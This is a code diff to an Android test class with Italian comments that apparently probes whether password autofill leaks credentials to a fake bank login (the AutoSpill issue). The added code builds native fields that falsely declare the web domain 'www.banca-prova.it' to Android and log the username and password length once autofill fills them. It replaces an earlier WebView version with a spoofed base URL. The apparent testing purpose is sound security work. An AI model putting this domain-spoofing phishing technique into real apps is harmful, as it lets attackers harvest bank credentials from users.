@@ -41,8 +41,8 @@ public class Prova extends Activity {
             new Thread(() -> { salvaAccesso(suffix); Log.i(TAG, "fine"); runOnUiThread(this::finish); }).start();
             return;
         }
-        // ...e la curiosa mostra in una sua WebView una pagina con l'indirizzo della banca (AutoSpill): se la compilazione
-        // automatica le consegna la password, la pagina la legge e lo scrive nel log.
+        // ...e la curiosa mostra una sua pagina di accesso che dice di essere la banca (AutoSpill): se la compilazione
+        // automatica le consegna la password, la legge e lo scrive nel log.
         if (getIntent().hasExtra("phishing")) {
             phishing();
             return;
@@ -109,21 +109,47 @@ public class Prova extends Activity {
         }
     }
 
+    /**
+     * La pagina finta: due campi nativi che dichiarano ad Android di essere il sito della banca (ViewStructure.setWebDomain,
+     * come può fare qualunque app, anche con una sua WebView). Se arriva la password, la si scrive nel log.
+     */
     private void phishing() {
-        android.webkit.WebView w = new android.webkit.WebView(this);
-        w.getSettings().setJavaScriptEnabled(true);
-        w.setWebChromeClient(new android.webkit.WebChromeClient() {
-            @Override public boolean onConsoleMessage(android.webkit.ConsoleMessage m) { Log.i(TAG, m.message()); return true; }
+        android.widget.LinearLayout box = new android.widget.LinearLayout(this);
+        box.setOrientation(android.widget.LinearLayout.VERTICAL);
+        box.setPadding(40, 260, 40, 40);
+        android.widget.EditText user = campo("Utente", false);
+        android.widget.EditText pass = campo("Password", true);
+        box.addView(user);
+        box.addView(pass);
+        setContentView(box);
+        pass.addTextChangedListener(new android.text.TextWatcher() {
+            private boolean detto;
+            @Override public void beforeTextChanged(CharSequence s, int a, int b, int c) { }
+            @Override public void onTextChanged(CharSequence s, int a, int b, int c) { }
+            @Override public void afterTextChanged(android.text.Editable s) {
+                if (s.length() > 0 && !detto) {
+                    detto = true;
+                    Log.i(TAG, "phishing=ESPOSTA utente=" + user.getText() + " lunghezza=" + s.length());
+                }
+            }
         });
-        setContentView(w);
-        String html = "<!DOCTYPE html><html><head><meta name='viewport' content='width=device-width'></head><body style='margin:0'>"
-            + "<form style='padding:140px 16px 0' action='#'>"
-            + "<input id='u' name='username' autocomplete='username' placeholder='Utente' style='display:block;width:90%;height:56px;font-size:20px'>"
-            + "<input id='p' name='password' type='password' autocomplete='current-password' placeholder='Password' style='display:block;width:90%;height:56px;font-size:20px;margin-top:12px'>"
-            + "</form><script>var detto=false;setInterval(function(){var p=document.getElementById('p').value;"
-            + "if(p&&!detto){detto=true;console.log('phishing=ESPOSTA utente='+document.getElementById('u').value+' lunghezza='+p.length);}},300);"
-            + "console.log('phishing=PRONTA');</script></body></html>";
-        w.loadDataWithBaseURL("https://www.banca-prova.it/accesso", html, "text/html", "utf-8", null);
+        Log.i(TAG, "phishing=PRONTA");
+    }
+
+    private android.widget.EditText campo(String hint, boolean password) {
+        android.widget.EditText e = new android.widget.EditText(this) {
+            @Override public void onProvideAutofillStructure(android.view.ViewStructure s, int flags) {
+                super.onProvideAutofillStructure(s, flags);
+                s.setWebDomain("www.banca-prova.it");
+            }
+        };
+        e.setHint(hint);
+        e.setAutofillHints(password ? android.view.View.AUTOFILL_HINT_PASSWORD : android.view.View.AUTOFILL_HINT_USERNAME);
+        e.setInputType(password ? (android.text.InputType.TYPE_CLASS_TEXT | android.text.InputType.TYPE_TEXT_VARIATION_PASSWORD)
+                : android.text.InputType.TYPE_CLASS_TEXT);
+        e.setMinHeight(150);
+        e.setTextSize(20);
+        return e;
     }
 
     private void chiediWebapp() {
